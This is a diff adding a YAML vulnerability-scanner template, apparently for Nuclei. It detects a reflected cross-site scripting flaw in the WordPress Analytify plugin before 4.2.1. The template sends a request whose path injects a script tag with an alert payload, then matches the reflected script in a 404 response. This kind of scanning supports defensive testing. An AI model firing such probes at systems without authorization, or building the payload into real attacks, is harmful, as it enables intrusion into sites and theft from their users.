@@ -1,0 +1,41 @@
+id: analytify-plugin-xss
+name: Analytify <4.2.1 - Cross-Site Scripting
+author: Akincibor
+severity: medium
+description: WordPress Analytify 4.2.1 does not escape the current URL before outputting it back in a 404 page when the 404 tracking feature is enabled, leading to reflected cross-site scripting.
+tags:
+- wp
+- wordpress
+- analytify
+- wpscan
+- wp-plugin
+- xss
+- vuln
+- nuclei
+references:
+- https://wpscan.com/vulnerability/b8415ed5-6fd0-42fe-9201-73686c1871c5
+info:
+  cwe-id: CWE-80
+  cvss-score: 5.4
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:L/UI:R/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /aa404bb?a</script><script>alert(/XSS/)</script>
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - text/javascript">alert(/XSS/)</script>
+    - wp-analytify
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 404
